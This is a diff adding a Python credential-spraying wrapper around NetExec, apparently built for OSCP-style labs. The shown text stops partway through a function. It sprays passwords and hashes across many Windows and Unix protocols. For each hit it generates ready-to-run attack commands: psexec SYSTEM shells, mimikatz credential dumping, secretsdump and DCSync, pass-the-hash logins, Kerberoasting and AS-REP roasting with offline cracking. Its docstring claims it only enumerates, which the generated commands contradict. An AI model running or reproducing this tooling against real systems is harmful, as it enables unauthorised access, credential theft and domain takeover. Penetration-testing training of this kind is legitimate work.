@@ -1,0 +1,3124 @@
+#!/usr/bin/env python3
+"""
+nxc_plus — credential spray & enumeration wrapper around NetExec (nxc)
+
+Runs nxc across multiple protocols and credential pairs, surfaces hits with
+suggested follow-up commands, and optionally outputs a ready-to-run shell
+script.  Never exploits — enumeration only.
+
+Requires: nxc (NetExec) on PATH.  pip install netexec
+"""
+import argparse
+import ipaddress
+import json
+import os
+import re
+import shlex
+import shutil
+import signal
+import socket
+import subprocess
+import sys
+import threading
+import time
+from concurrent.futures import ThreadPoolExecutor, as_completed, Future
+from dataclasses import dataclass, field
+from datetime import datetime
+from enum import Enum
+from typing import Iterable
+
+# ─── Tee — mirror stdout to file ───────────────────────────────────────
+_ANSI_RE = re.compile(r"\033\[[0-9;]*[mABCDEFGHJKSTfnsulh]")
+
+# NetExec sometimes spews a multi-line Rich traceback / error (broken pipe,
+# access-denied mid-enum, unsupported op). Those lines have no nxc prefix and
+# no [*]/[-]/[+] marker, so _parse_nxc_findings lets them through — which once
+# made a failed --shares render as "shares (106)" of traceback. Treat them as
+# noise. Real share/SAM/LSA/GPP result lines never contain these tokens.
+_NXC_NOISE_RE = re.compile(
+    r"[│╭╮╰╯├┤❱┌┐└┘┄┈]"                     # rich traceback frame / box drawing
+    r"|Traceback \(most recent call last\)"
+    r"|\[Errno \d+\]"                          # OSError text
+    r"|Broken pipe"
+    r"|\b\w+\.py:\d+\b"                         # python source ref (connection.py:187)
+    r"|^\[\d\d:\d\d:\d\d\]\s+(?:ERROR|CRITICAL)"  # nxc timestamped error line
+    r"|^(?:ERROR|CRITICAL)\b"
+)
+def _is_nxc_noise(line: str) -> bool:
+    return bool(_NXC_NOISE_RE.search(line))
+
+def _nxc_errored(stdout: str) -> bool:
+    """True when nxc emitted a hard error/traceback (not just a [-] miss)."""
+    s = _ANSI_RE.sub("", stdout)
+    return ("Traceback (most recent call last)" in s or "[Errno" in s
+            or re.search(r"\]\s+(?:ERROR|CRITICAL)\b", s) is not None)
+
+
+class Tee:
+    """Mirror sys.stdout to a file with ANSI codes stripped."""
+    def __init__(self, path: str) -> None:
+        self._file   = open(path, "w", encoding="utf-8", errors="replace")
+        self._stdout = sys.__stdout__
+    def write(self, data: str) -> int:
+        self._stdout.write(data)
+        self._file.write(_ANSI_RE.sub("", data))
+        return len(data)
+    def flush(self) -> None:
+        self._stdout.flush(); self._file.flush()
+    def isatty(self) -> bool:
+        return self._stdout.isatty()
+    def fileno(self) -> int:
+        return self._stdout.fileno()
+    def close(self) -> None:
+        sys.stdout = self._stdout
+        self._file.flush(); self._file.close()
+
+
+# ─── Colors ────────────────────────────────────────────────────────────
+RED = GREEN = YELLOW = BLUE = CYAN = ORANGE = MAGENTA = BOLD = DIM = RESET = ""
+_COLOR_CODES = {
+    "RED": "\033[91m", "GREEN": "\033[92m", "YELLOW": "\033[93m",
+    "BLUE": "\033[94m", "CYAN": "\033[96m", "ORANGE": "\033[38;5;208m",
+    "MAGENTA": "\033[95m",
+    "BOLD": "\033[1m", "DIM": "\033[2m",   "RESET": "\033[0m",
+}
+
+def configure_colors(no_color: bool) -> None:
+    if no_color or not sys.stdout.isatty():
+        return
+    for name, code in _COLOR_CODES.items():
+        globals()[name] = code
+
+
+# "#" comment tags in the output — highlighted orange so labels stand out
+# from the commands beneath them.
+_COMMENT_RE = re.compile(r"#[^\n]*")
+def hl_comment(text: str, base: str = "") -> str:
+    if not ORANGE:
+        return text
+    return _COMMENT_RE.sub(lambda m: f"{ORANGE}{m.group(0)}{RESET}{base}", text)
+
+# NT hash (32 hex) or LM:NT pair — highlighted orange in dumped output so the
+# crackable/PtH-able hashes stand out.
+_HASH_RE = re.compile(r"\b[a-fA-F0-9]{32}(?::[a-fA-F0-9]{32})?\b")
+def hl_hash(text: str, base: str = "") -> str:
+    if not ORANGE:
+        return text
+    return _HASH_RE.sub(lambda m: f"{ORANGE}{m.group(0)}{RESET}{base}", text)
+
+
+# ─── Protocol config ───────────────────────────────────────────────────
+ALL_PROTOCOLS      = ["smb","ssh","ldap","ftp","wmi","winrm","rdp","vnc","mssql","nfs"]
+LOCAL_AUTH_PROTOS  = {"smb","wmi","winrm","rdp","mssql"}
+WINDOWS_PROTOS     = {"smb","winrm","wmi","rdp","mssql","ldap"}
+# nxc protocols with no -d / --local-auth flag. Passing either makes nxc print
+# its global usage, which used to be parsed as one rejection per usage line.
+NO_SCOPE_FLAGS     = {"ssh","ftp","nfs","vnc"}
+
+PROTOCOL_PORTS = {
+    "smb":445,"ssh":22,"ldap":389,"ftp":21,"wmi":135,
+    "winrm":5985,"rdp":3389,"vnc":5900,"mssql":1433,"nfs":2049,
+}
+
+# Web-content wordlist for the directory brute-force hints: a full path, so the
+# command runs from any folder. First one that exists on this machine wins.
+WEB_WORDLIST = next((w for w in (
+    "/usr/share/seclists/Discovery/Web-Content/raft-medium-directories.txt",
+    "/usr/share/seclists/Discovery/Web-Content/common.txt",
+    "/usr/share/wordlists/dirb/common.txt",
+) if os.path.exists(w)), "/usr/share/wordlists/dirb/common.txt")
+
+
+def web_hint(port: int, tls: bool = False, note: str = "") -> str:
+    """Next-step line for a web service on any port."""
+    url = f"{'https' if tls else 'http'}://{{ip}}" + ("" if port in (80, 443) else f":{port}")
+    k = " -k" if tls else ""
+    return (f"web: whatweb {url}; gobuster dir -u {url}{k} -w {WEB_WORDLIST} -x php,txt,html,bak; "
+            f"nikto -h {url}" + (f"  ({note})" if note else ""))
+
+
+# port -> one-line OSCP next-step hint ({ip} is filled in)
+PORT_HINTS = {
+    21:  "anonymous login? ftp {ip}  (try anonymous:anonymous); check version for exploits",
+    22:  "ssh — grab banner; brute only if you have a userlist: hydra -L u -P p ssh://{ip}",
+    23:  "telnet {ip} — cleartext, grab banner",
+    25:  "smtp user enum: smtp-user-enum -M VRFY -U users.txt -t {ip}",
+    53:  "DNS — try zone transfer: dig axfr @{ip} {domain}",
+    80:  web_hint(80),
+    88:  "KERBEROS = Domain Controller. kerbrute userenum --dc {ip} -d {domain} /usr/share/seclists/Usernames/Names/names.txt; AS-REP roast",
+    110: "pop3 — nc {ip} 110, try creds",
+    111: "rpcbind/NFS: rpcinfo {ip}; showmount -e {ip}",
+    135: "msrpc: impacket-rpcdump {ip} | grep -i ncacn",
+    139: "netbios/smb: enum4linux-ng {ip}; nxc smb {ip}",
+    143: "imap — nc {ip} 143",
+    161: "SNMP (udp): snmpwalk -v2c -c public {ip}  (try public/private)",
+    389: "ldap: nxc ldap {ip}; ldapsearch -x -H ldap://{ip} -s base namingcontexts",
+    443: web_hint(443, tls=True),
+    445: "SMB: nxc smb {ip} --shares; smbclient -L //{ip} -N; enum4linux-ng {ip}  (nxc3 auto-enums shares/SAM/LSA on a valid login)",
+    873: "rsync: rsync -av --list-only rsync://{ip}/  (list modules, often anon-readable); then pull a module's files",
+    1433:"mssql: nxc mssql {ip}; impacket-mssqlclient {user}:{pass}@{ip}  (try sa)",
+    1521:"oracle TNS: odat sidguesser -s {ip}; odat all -s {ip}  (SID brute then creds)",
+    2049:"NFS: showmount -e {ip}; mount -t nfs {ip}:/<share> /mnt",
+    3306:"mysql: mysql -h {ip} -u root  (try no password)",
+    3389:"RDP: nxc rdp {ip}; xfreerdp3 /v:{ip} /u:{user} /p:{pass} /cert:ignore",
+    5432:"postgres: psql -h {ip} -U postgres",
+    5900:"VNC: vncviewer {ip}  (often no/weak auth)",
+    5985:"WinRM: nxc winrm {ip}; evil-winrm -i {ip} -u {user} -p {pass}",
+    47001:"WinRM's second HTTPAPI listener — not a web app, gobuster finds nothing: use 5985/5986",
+    5986:"WinRM/TLS: nxc winrm {ip}; evil-winrm -i {ip} -u {user} -p {pass} -S  (ignore cert)",
+    6379:"redis: redis-cli -h {ip}  (often unauth); try CONFIG GET dir / module load",
+    8080:web_hint(8080, note="Tomcat? /manager, default creds"),
+    8443:"https-alt: whatweb https://{ip}:8443; nikto -h https://{ip}:8443  (ManageEngine/AppManager etc — check for default creds + CVEs by product/version)",
+    11211:"memcached: nc {ip} 11211 then 'stats'/'version'; memcdump --servers={ip}  (unauth data)",
+    27017:"mongodb: mongosh mongodb://{ip}  (often no auth); show dbs",
+}
+
+DEFAULT_WORKERS          = 15
+DEFAULT_TARGET_WORKERS   = 3
+NETEXEC_TIMEOUT          = 30
+SUBPROCESS_TIMEOUT       = 45
+PORT_PROBE_TIMEOUT       = 2.0
+MAX_CONSECUTIVE_TIMEOUTS = 3
+DEFAULT_MAX_CIDR_HOSTS   = 1024
+DEFAULT_SPRAY_DELAY      = 0     # no delay by default (OSCP boxes have no lockout)
+WORDLIST                 = "/usr/share/wordlists/rockyou.txt"
+HOME                     = os.path.expanduser("~")   # for RDP /drive share, not hardcoded
+# Default Windows shares — seeing these tells you nothing. ANYTHING else that is
+# readable is where creds/configs/flags hide, on every box (not lab-specific).
+STANDARD_SHARES          = {"ADMIN$", "C$", "D$", "E$", "F$", "G$", "IPC$",
+                            "PRINT$", "SYSVOL", "NETLOGON", "FAX$", "CERTENROLL"}
+
+
+# ─── Data classes ──────────────────────────────────────────────────────
+class AuthType(str, Enum):
+    PASSWORD = "password"
+    HASH     = "hash"
+    KERBEROS = "kerberos"
+
+
+@dataclass(frozen=True)
+class Cred:
+    user: str; secret: str; auth_type: AuthType
+    @property
+    def is_hash(self) -> bool:     return self.auth_type == AuthType.HASH
+    @property
+    def is_kerberos(self) -> bool: return self.auth_type == AuthType.KERBEROS
+
+
+@dataclass
+class Success:
+    protocol: str; local_auth: bool; domain: str; user: str
+    secret: str; auth_type: AuthType
+    is_admin: bool = False; is_guest: bool = False; raw_message: str = ""
+    @property
+    def is_hash(self) -> bool:     return self.auth_type == AuthType.HASH
+    @property
+    def is_kerberos(self) -> bool: return self.auth_type == AuthType.KERBEROS
+    @property
+    def scope(self) -> str:
+        # SSH, FTP, VNC and NFS have no domain logins: an account that works
+        # there is local to the box. Only Windows protocols without
+        # --local-auth are domain logins.
+        return "local" if (self.local_auth or self.protocol not in WINDOWS_PROTOS) else "domain"
+    @property
+    def label(self) -> str:  return f"{self.protocol.upper()} ({self.scope})"
+
+
+@dataclass
+class TargetResult:
+    target: str
+    real_ip: str = ""; hostname: str = ""; domain: str = ""
+    is_dc: bool = False; elapsed: float = 0.0
+    open_protocols:   list[str]  = field(default_factory=list)
+    closed_protocols: list[str]  = field(default_factory=list)
+    successes:        list[Success] = field(default_factory=list)
+    guests:           list[Success] = field(default_factory=list)
+    anon_smb: bool = False
+    anon_smb_lines:   list[str]  = field(default_factory=list)
+    share_lines:      list[str]  = field(default_factory=list)   # auto-enum shares
+    protocol_lines:   dict[str, list[tuple[str,str]]] = field(default_factory=dict)
+    target_info: str = ""; scanned: bool = True; skipped_reason: str = ""
+    target_info_proto: str = ""        # which protocol's banner target_info is
+    nmap_ports: list[tuple[int,str,str]] = field(default_factory=list)  # (port, service, version)
+    cred_enum:  list[tuple[str,list[str]]] = field(default_factory=list)  # credentialed enum sections
+    pivot_subnets: list[str] = field(default_factory=list)   # dual-homed → hidden nets
+    domain_users:  list[str] = field(default_factory=list)   # clean usernames (for spray/roast)
+    plaintext:     list[str] = field(default_factory=list)   # cleartext creds from LSA/GPP
+    loot_hashes:   list[str] = field(default_factory=list)   # NTLM user:rid:lm:nt:::
+
+
+# ─── CME-style formatter ───────────────────────────────────────────────
+_PROTO_W = 12; _IP_W = 16; _PORT_W = 7; _HOST_W = 17
+
+def _cme_prefix(proto: str, ip: str, port: int|str, hostname: str) -> str:
+    return (f"{proto.upper():<{_PROTO_W}}"
+            f"{ip:<{_IP_W}}"
+            f"{str(port):<{_PORT_W}}"
+            f"{(hostname or ip)[:(_HOST_W-1)]:<{_HOST_W}}")
+
+def cme_line(proto,ip,port,hostname,marker,msg,color="") -> str:
+    prefix = _cme_prefix(proto,ip,port,hostname)
+    body   = f"{marker} {msg}"
+    return f"{prefix}{color}{body}{RESET}" if color else f"{prefix}{body}"
+
+import textwrap
+
+def _wrap(text: str, indent: int, width: int|None = None) -> list[str]:
+    """Wrap plain text to the terminal, every line indented the same."""
+    # textwrap's width includes the indent it adds, so pass the full width
+    width = max(indent + 30, width or _SEP_W)
+    return textwrap.wrap(text, width=width,
+                         initial_indent=" " * indent, subsequent_indent=" " * indent,
+                         break_long_words=False, break_on_hyphens=False) or [" " * indent]
+
+_HINT_LABEL = re.compile(r"^([A-Za-z][\w /+-]{0,24}?):\s+(.*)$")
+
+def _split_hint(hint: str) -> tuple[str, list[str]]:
+    """'web: whatweb u; gobuster ...; nikto ...  (note)'  ->  ('web', [cmd, cmd, cmd (note)])
+    One command per line reads; three on one line wraps into soup."""
+    label, rest = "", hint.strip()
+    m = _HINT_LABEL.match(rest)
+    if m and not m.group(1).lower().startswith(("http", "https")):
+        label, rest = m.group(1).strip(), m.group(2).strip()
+    note = ""
+    nm = re.search(r"\s{2,}\(([^()]*)\)\s*$", rest)
+    if nm:
+        note, rest = nm.group(1), rest[:nm.start()].rstrip()
+    cmds = [c.strip() for c in re.split(r";\s+(?=[A-Za-z])", rest) if c.strip()]
+    if note and cmds:
+        cmds[-1] = f"{cmds[-1]}   # {note}"
+    return label, cmds
+
+
+def _marker_color(marker: str) -> str:
+    return {"[+]":GREEN,"[-]":RED,"[*]":CYAN,"[!]":YELLOW}.get(marker,"")
+
+def print_cme(proto,ip,port,hostname,marker,msg) -> None:
+    print(cme_line(proto,ip,port,hostname,marker,msg,color=_marker_color(marker)),flush=True)
+
+def print_info(marker: str, msg: str, indent: int = 0) -> None:
+    color = _marker_color(marker)
+    body  = f"{'  '*indent}{marker} {hl_comment(msg, color)}"
+    print(f"{color}{body}{RESET}" if color else body, flush=True)
+
+_SEP_W = min(max(shutil.get_terminal_size((100, 24)).columns, 64), 140)
+_SEP = f"{DIM}{'─'*_SEP_W}{RESET}"
+
+
+# ─── nxc output parsing ────────────────────────────────────────────────
+def parse_nxc_line(line: str) -> tuple[str|None,str]:
+    for m in ("[+]","[-]","[*]","[!]"):
+        idx = line.find(m)
+        if idx != -1:
+            return m, line[idx+4:].strip()
+    return None, line.strip()
+
+_SUCCESS_FLAG = re.compile(r"\s*\((pwn3d!?|guest|admin[^()]*)\)", re.I)
+
+def parse_success_message(msg: str) -> tuple[str,str,str,bool,bool]:
+    cleaned = msg.strip()
+    is_admin = is_guest = False
+    # The flag is not always last. nxc ssh on Windows prints
+    #   user:pass (Pwn3d!) with UAC - Windows - Shell access!
+    # and the old end-anchored match missed it, so the one protocol that had
+    # just proven admin rights was shown as a plain valid user.
+    # nxc ssh appends its shell verdict after the secret, flag or not:
+    #   user:pass Linux - Shell access!     user:pass Network Devices
+    # Without stripping it the secret came out as "pass Linux - Shell access!".
+    cleaned = re.sub(r"\s*(with UAC - )?(Windows|Linux|Network Devices)( - Shell access!)?\s*$",
+                     "", cleaned)
+    m = _SUCCESS_FLAG.search(cleaned)
+    if m:
+        flag = m.group(1).lower()
+        if   "guest" in flag:                 is_guest = True
+        elif "pwn3d" in flag or "adm" in flag: is_admin = True
+        cleaned = cleaned[:m.start()].rstrip()
+    cleaned = re.sub(r"\s*\([^()]*\)\s*$", "", cleaned).rstrip()   # e.g. (keyfile: ...)
+    if not cleaned or ":" not in cleaned:
+        return "", cleaned, "", is_admin, is_guest
+    head, secret = cleaned.split(":", 1)
+    if "\\" in head:
+        domain, user = head.split("\\", 1)
+    else:
+        domain, user = "", head
+    return domain.strip(), user.strip(), secret, is_admin, is_guest
+
+def extract_ipv4(text: str) -> str|None:
+    m = re.search(r"\b\d{1,3}(?:\.\d{1,3}){3}\b", text)
+    return m.group(0) if m else None
+
+def looks_like_dc(info: str) -> bool:
+    if not info: return False
+    m = re.search(r"name:([^\s)]+)", info, re.IGNORECASE)
+    if not m: return False
+    return bool(re.search(r"\bdc\d*\b|^dc|pdc|addc", m.group(1).lower()))
+
+def extract_ssh_hostname(info: str) -> str:
+    """Extract hostname from SSH banners if possible."""
+    patterns = [
+        r"name:([^\s)]+)",
+        r"hostname[:=]\s*([^\s]+)",
+        r"server[:=]\s*([^\s]+)",
+    ]
+    for pattern in patterns:
+        m = re.search(pattern, info, re.IGNORECASE)
+        if m:
+            return m.group(1).upper()
+    return ""
+
+def extract_hostname(info: str) -> str:
+    if not info:
+        return ""
+    m = re.search(r"name:([^\s)]+)", info, re.IGNORECASE)
+    if m:
+        return m.group(1).upper()
+    return extract_ssh_hostname(info)
+
+def extract_domain(info: str) -> str:
+    # The NetBIOS/local name sits on "(local)" lines and is NOT the Kerberos
+    # realm. Skip those so we keep the FQDN (e.g. corp.local), not the short name.
+    if "(local)" in info.lower():
+        return ""
+    m = re.search(r"domain:([^\s)]+)", info, re.IGNORECASE)
+    return m.group(1) if m else ""
+
+
+# ─── Shell-safe quoting ────────────────────────────────────────────────
+def q(v: str|None) -> str:
+    if v is None or v == "": return "''"
+    return shlex.quote(str(v))
+
+
+def _route_to(ip: str) -> tuple[str, str]:
+    """(interface, gateway) the kernel would use to reach ip, or ("", "")."""
+    try:
+        out = subprocess.run(["ip", "route", "get", ip], capture_output=True,
+                             text=True, timeout=3).stdout
+    except (OSError, subprocess.SubprocessError):
+        return "", ""
+    dev = re.search(r"\bdev\s+(\S+)", out)
+    via = re.search(r"\bvia\s+(\S+)", out)
+    return (dev.group(1) if dev else ""), (via.group(1) if via else "")
+
+
+_SYS_NET = "/sys/class/net"
+
+
+def _is_pivot_dev(dev: str) -> bool:
+    """A pivot tunnel: ligolo / tun1+ / tap / wg / ppp by name, or any tun/tap
+    device whatever it is called - ligolo-ng lets you name the interface
+    (int_net, intnet ...), and the kernel marks every tun/tap device with
+    /sys/class/net/<dev>/tun_flags. The exam VPN on tun0 is not a pivot."""
+    if not dev or dev == "tun0":
+        return False
+    if re.match(r"(ligolo|tun|tap|wg|ppp)", dev):
+        return True
+    return os.path.exists(os.path.join(_SYS_NET, dev, "tun_flags"))
+
+
+def _nxc_noise(text: str) -> str | None:
+    """nxc wrote something about itself instead of a result. Returns a short
+    reason, or None when stderr looks like real per-credential output.
+    - usage text: a flag that protocol does not take
+    - a Python traceback: nxc crashed (seen: FileExistsError from a race in
+      its --log file creation when several nxc start at once)"""
+    t = (text or "").lstrip()
+    head = t[:400].lower()
+    if head.startswith("usage: nxc") or "error: unrecognized arguments" in head or "error: argument" in head:
+        return "nxc printed its usage (a flag this protocol does not take)"
+    if "traceback (most recent call last)" in t.lower():
+        last = [ln.strip() for ln in t.strip().splitlines() if ln.strip()][-1]
+        return f"nxc crashed: {last[:90]}"
+    return None
+
+
+def _is_nxc_usage(text: str) -> bool:
+    return _nxc_noise(text) is not None
+
+
+# ─── Honest privilege label ────────────────────────────────────────────
+# What nxc's "Pwn3d!" actually proves, per protocol. On smb and wmi it means
+# administrative access. On winrm and rdp it means the account may log in
+# interactively, which the Remote Management Users / Remote Desktop Users
+# groups grant to accounts that are NOT administrators. Calling all of them
+# "LOCAL ADMIN" claimed a privilege the output never showed.
+ADMIN_PWN3D = {"smb", "wmi", "mssql"}
+# Purple means "you get a shell": that is what you act on, admin or not.
+# Any winrm or rdp login is a shell; an ssh login is a shell unless nxc said
+# otherwise ("Network Devices" = logged in, no usable shell).
+SHELL_PROTOS = {
+    "winrm": "SHELL · user, via Remote Management Users (or admin)",
+    "rdp":   "SHELL · RDP login",
+}
+
+
+def _ssh_pwn3d_label(raw: str) -> str:
+    """nxc ssh decides Pwn3d from `id; sudo -ln` on Linux (root, or sudo ALL
+    without a password) and from `whoami /priv` on Windows: SeDebugPrivilege
+    is an elevated admin shell, SeUndockPrivilege alone is an Administrators
+    member whose shell is UAC-filtered, which nxc prints as 'with UAC'."""
+    low = (raw or "").lower()
+    if "with uac" in low:
+        # nxc infers this from SeUndockPrivilege in `whoami /priv`. Standard
+        # users on Windows 10 have that privilege too, so on its own it proves
+        # nothing. The caller downgrades it when SMB or WMI on the same host
+        # already said the account is not an admin.
+        return "SHELL · admin? unconfirmed, nxc guessed from SeUndockPrivilege — run whoami /groups"
+    if "windows" in low:
+        return "ADMIN · elevated shell"
+    return "ROOT · root shell, or sudo ALL without a password"
+
+
+def privilege_label(is_guest: bool, is_admin: bool,
+                    is_dc: bool, local_auth: bool,
+                    protocol: str = "smb", raw: str = "") -> tuple[str, str]:
+    """Qualifier shown next to a successful login, kept honest:
+    Pwn3d on smb/wmi/mssql is administrative access, and on a DC with a domain
+    cred that is Domain Admin; Pwn3d on winrm/rdp/ssh is an interactive shell,
+    which is not the same as being an admin; a guest mapping is not real auth;
+    else a plain valid user. Returns (ansi_color_prefix, bracket_text)."""
+    proto = (protocol or "").lower()
+    if is_guest:
+        return (YELLOW, "[guest]")
+    # A shell or an admin hit is purple: the thing to act on. Plain valid
+    # users stay green, and green had come to mean nothing much.
+    if proto == "ssh":
+        if is_admin:
+            lbl = _ssh_pwn3d_label(raw)
+            return ((YELLOW if "unconfirmed" in lbl else RED + BOLD), f"[{lbl}]")
+        if "network devices" in (raw or "").lower():
+            return (GREEN, "[valid user · logged in, no usable shell]")
+        return (MAGENTA + BOLD, "[SHELL · user]")
+    if proto in SHELL_PROTOS:
+        return (MAGENTA + BOLD, f"[{SHELL_PROTOS[proto]}]")
+    if is_admin and is_dc and not local_auth and proto in ADMIN_PWN3D:
+        return (RED + BOLD, "[DOMAIN ADMIN · admin on the DC]")
+    if is_admin and proto == "mssql":
+        return (RED + BOLD, "[SYSADMIN · on the SQL instance]")
+    if is_admin:
+        return (RED + BOLD, "[LOCAL ADMIN · Pwn3d on smb/wmi is the real admin test]")
+    return (GREEN, "[valid local user]" if local_auth else "[valid user]")
+
+
+# ─── Suggested commands ────────────────────────────────────────────────
+def build_suggestions(s: Success, ip: str, hostname: str,
+                      is_dc: bool, extra_hash: str|None) -> list[tuple[str,str]]:
+    proto  = s.protocol
+    user   = s.user or ""
+    domain = s.domain or ""
+    secret = s.secret or ""
+    pth_hash = secret if s.is_hash else (extra_hash or "")
+
+    qip = q(ip); quser = q(user); qdom = q(domain) if domain else "''"
+    qpw = q(secret) if not s.is_hash else "''"
+    if domain:
+        url_pw   = f"{domain}/{user}:{secret}@{ip}"
+        url_nopw = f"{domain}/{user}@{ip}"
+    else:
+        url_pw   = f"{user}:{secret}@{ip}"
+        url_nopw = f"{user}@{ip}"
+    qurl_pw   = q(url_pw);   qurl_nopw = q(url_nopw)
+    qfqdn     = q(f"{hostname}.{domain}" if hostname and domain else (hostname or ip))
+    qhash     = q(pth_hash) if pth_hash else "''"
+    if domain and not s.is_hash:  qsmb_user = q(f"{domain}\\{user}%{secret}")
+    elif not s.is_hash:           qsmb_user = q(f"{user}%{secret}")
+    else:                         qsmb_user = q(f"{domain}\\{user}" if domain else user)
+
+    e: list[tuple[str,str]] = []
+
+    if s.auth_type == AuthType.PASSWORD:
+        if proto == "smb":
+            # shares/SAM/LSA are auto-pulled by cred-enum above, so suggest only
+            # what is NOT already done — and gate admin-only actions on is_admin.
+            if is_dc:
+                if s.is_admin:   # admin on the DC == DCSync the whole domain
+                    e.append(("secretsdump -just-dc (DCSync)",
+                                  f"impacket-secretsdump -just-dc {qurl_pw}"))
+                e.append(("smbclient (interactive)",
+                              f"smbclient //{ip}/<SHARE> -U {qsmb_user}"))
+            else:
+                if s.is_admin:   # Pwn3d — get a SYSTEM shell / reuse creds elsewhere
+                    e += [("psexec (SYSTEM shell)",
+                               f"impacket-psexec {qurl_pw}"),
+                          ("mimikatz (in-memory creds — run from SYSTEM shell)",
+                               f"mimikatz.exe \"privilege::debug\" \"sekurlsa::logonpasswords\" \"exit\""),
+                          ("secretsdump (re-dump / other hosts)",
+                               f"impacket-secretsdump {qurl_pw}")]
+                else:            # plain user — hunt readable shares for creds
+                    e += [("enum4linux-ng",
+                               f"enum4linux-ng -A -u {quser} -p {qpw} {qip}"),
+                          ("spider shares for creds",
+                               f"nxc smb {qip} -u {quser} -p {qpw} -M spider_plus")]
+                e.append(("smbclient (interactive)",
+                              f"smbclient //{ip}/<SHARE> -U {qsmb_user}"))
+        elif proto == "winrm":
+            e.append(("evil-winrm", f"evil-winrm -i {qip} -u {quser} -p {qpw}"))
+        elif proto == "wmi":
+            e.append(("wmiexec",    f"impacket-wmiexec {qurl_pw}"))
+        elif proto == "rdp":
+            e.append(("xfreerdp3",
+                       f"xfreerdp3 /u:{quser} /p:{qpw} /d:{qdom} /v:{qip} "
+                       f"/dynamic-resolution /drive:share,{HOME} /cert:ignore"))
+        elif proto == "mssql":
+            e.append(("mssqlclient",
+                       f"impacket-mssqlclient {qurl_pw} -windows-auth"))
+        elif proto == "ldap" and is_dc:
+            e += [("kerbrute userenum",
+                       f"kerbrute userenum --dc {qip} -d {qdom} "
+                       f"/usr/share/seclists/Usernames/Names/names.txt"),
+                  ("AS-REP roast + crack",
+                       f"impacket-GetNPUsers {qdom}/{quser}:{qpw} -request "
+                       f"-outputfile asrep.hash -dc-ip {qip}  &&  "
+                       f"john --format=krb5asrep asrep.hash --wordlist={WORDLIST}"),
+                  ("Kerberoast + crack",
+                       f"impacket-GetUserSPNs -request -dc-ip {qip} "
+                       f"{qdom}/{quser}:{qpw} -outputfile kerb.hash  &&  "
+                       f"john --format=krb5tgs kerb.hash --wordlist={WORDLIST}"),
+                  ("BloodHound",
+                       f"bloodhound-python -u {quser} -p {qpw} -d {qdom} "
+                       f"-dc {qfqdn} -ns {qip} -c All --zip"),
+                  ("ldapdomaindump",
+                       f"ldapdomaindump -u "
+                       f"{q(domain+chr(92)+user) if domain else quser} "
+                       f"-p {qpw} {qip}")]
+        elif proto == "ldap":
+            e.append(("ldapdomaindump",
+                       f"ldapdomaindump -u "
+                       f"{q(domain+chr(92)+user) if domain else quser} "
+                       f"-p {qpw} {qip}"))
+        elif proto == "ssh":
+            e.append(("ssh",
+                       f"ssh -o UserKnownHostsFile=/dev/null "
+                       f"-o StrictHostKeyChecking=no {q(user+'@'+ip)}"))
+            if s.is_admin and "with uac" in (s.raw_message or "").lower():
+                e.append(("admin or not? nxc guessed from SeUndockPrivilege, which standard users have too",
+                          "whoami /groups | findstr /i administrators   # listed = admin (UAC-filtered: bypass UAC); absent = plain user, go privesc"))
+        elif proto == "ftp":
+            e += [("ftp (active)",   f"ftp -A {qip}"),
+                  ("wget recursive", f"wget -r ftp://{q(user)}:{q(secret)}@{ip}/")]
+        elif proto == "vnc":
+            e.append(("vncviewer", f"vncviewer {qip}"))
+        elif proto == "nfs":
+            e += [("showmount",   f"showmount -e {qip}"),
+                  ("mount NFS",   f"sudo mkdir -p /mnt/nfs && "
+                                  f"sudo mount -t nfs -o nolock,vers=3 "
+                                  f"{ip}:<EXPORT> /mnt/nfs")]
+    elif s.auth_type == AuthType.HASH:
+        ha = q(pth_hash) if pth_hash else "NT"
+        if proto == "smb":
+            # shares auto-pulled by cred-enum; gate admin-only PtH actions.
+            if is_dc:
+                if s.is_admin:
+                    e.append(("secretsdump -just-dc [PtH] (DCSync)",
+                                  f"impacket-secretsdump -just-dc {qurl_nopw} -hashes :{ha}"))
+                e.append(("smbclient [PtH]",
+                              f"nxc smb {qip} -u {quser} -H {qhash} --shares  # then smbclient -N / --pw-nt-hash"))
+            else:
+                if s.is_admin:
+                    e += [("psexec [PtH] (SYSTEM shell)",
+                               f"impacket-psexec {qurl_nopw} -hashes :{ha}"),
+                          ("mimikatz (in-memory creds — run from SYSTEM shell)",
+                               f"mimikatz.exe \"privilege::debug\" \"sekurlsa::logonpasswords\" \"exit\""),
+                          ("wmiexec [PtH]",
+                               f"impacket-wmiexec {qurl_nopw} -hashes :{ha}"),
+                          ("secretsdump [PtH] (other hosts)",
+                               f"impacket-secretsdump {qurl_nopw} -hashes :{ha}")]
+                else:
+                    e.append(("spider shares for creds [PtH]",
+                                  f"nxc smb {qip} -u {quser} -H {qhash} -M spider_plus"))
+        elif proto == "winrm":
+            e.append(("evil-winrm [PtH]",
+                       f"evil-winrm -i {qip} -u {quser} -H {qhash}"))
+        elif proto == "wmi":
+            e.append(("wmiexec [PtH]",
+                       f"impacket-wmiexec {qurl_nopw} -hashes :{ha}"))
+        elif proto == "rdp":
+            e.append(("xfreerdp3 [PtH]",
+                       f"xfreerdp3 /u:{quser} /pth:{qhash} /d:{qdom} /v:{qip} "
+                       f"/dynamic-resolution /drive:share,{HOME} /cert:ignore"))
+        elif proto == "mssql":
+            e.append(("mssqlclient [PtH]",
+                       f"impacket-mssqlclient {qurl_nopw} -hashes :{ha} -windows-auth"))
+        elif proto == "ldap" and is_dc:
+            e += [("BloodHound [PtH]",
+                       f"bloodhound-python -u {quser} --hashes :{ha} "
+                       f"-d {qdom} -dc {qfqdn} -ns {qip} -c All --zip"),
+                  ("Kerberoast [PtH] + crack",
+                       f"impacket-GetUserSPNs -request -dc-ip {qip} "
+                       f"-hashes :{ha} {qdom}/{quser} -outputfile kerb.hash  &&  "
+                       f"john --format=krb5tgs kerb.hash --wordlist={WORDLIST}")]
+        elif proto == "ldap":
+            e.append(("getTGT",
+                       f"impacket-getTGT {qdom}/{quser} -hashes :{ha}"))
+    elif s.auth_type == AuthType.KERBEROS:
+        if proto == "smb":
+            e.append(("psexec -k", f"impacket-psexec -k -no-pass {qurl_nopw}"))
+            if is_dc:
+                e.append(("secretsdump -k",
+                           f"impacket-secretsdump -just-dc -k -no-pass {qurl_nopw}"))
+        elif proto == "winrm":
+            e.append(("evil-winrm -r",
+                       f"evil-winrm -i {qip} -u {quser} -r {qdom}"))
+        elif proto == "ldap" and is_dc:
+            e.append(("BloodHound -k",
+                       f"bloodhound-python -u {quser} -k --no-pass "
+                       f"-d {qdom} -dc {qfqdn} -ns {qip} -c All --zip"))
+    return e
+
+
+# ─── Display ───────────────────────────────────────────────────────────
+def build_suggestion_blocks(result: TargetResult, extra_hash: str|None
